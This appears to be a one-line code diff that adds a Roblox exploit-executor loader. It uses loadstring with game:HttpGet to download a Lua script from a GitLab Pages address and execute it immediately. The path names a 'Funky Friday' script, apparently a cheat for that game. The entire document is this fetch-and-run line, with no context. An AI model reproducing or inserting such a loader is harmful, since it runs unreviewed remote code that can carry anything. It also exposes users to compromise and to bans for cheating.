@@ -1,0 +1,1 @@
+loadstring(game:HttpGet('https://ltseverydayyou.gitlab.io/uuuuuuu/Funky%20Friday/SexyPlayer.lua'))();
